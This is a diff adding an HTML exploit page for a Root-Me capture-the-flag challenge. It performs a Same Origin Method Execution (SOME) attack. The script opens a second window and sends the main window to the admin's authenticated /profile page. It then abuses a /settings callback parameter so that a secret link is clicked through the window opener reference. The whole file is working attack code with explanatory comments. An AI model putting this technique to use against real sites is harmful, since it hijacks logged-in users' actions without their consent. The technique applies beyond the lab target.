@@ -1,0 +1,24 @@
+<!DOCTYPE html>
+<html>
+<body>
+<script>
+  var qs = new URLSearchParams(location.search);
+  var role = qs.get('role');
+  var base = 'http://challenge01.root-me.org:58010';
+  if (role === 'win1') {
+    // Runs AFTER becoming same-origin with the admin's tab.
+    // Wait for the admin tab to finish loading /profile, then hijack
+    // the secret anchor's click() via the opener reference (SOME attack).
+    setTimeout(function () {
+      document.location = base +
+        '/settings?edit=opener.document.body.lastElementChild.lastElementChild.lastElementChild.click';
+    }, 2500);
+  } else {
+    // MAIN: open WIN1 (stays on our own origin for now), then navigate
+    // ourselves (MAIN) to the admin's authenticated target page.
+    window.open(location.pathname + '?role=win1', '_blank');
+    document.location = base + '/profile';
+  }
+</script>
+</body>
+</html>
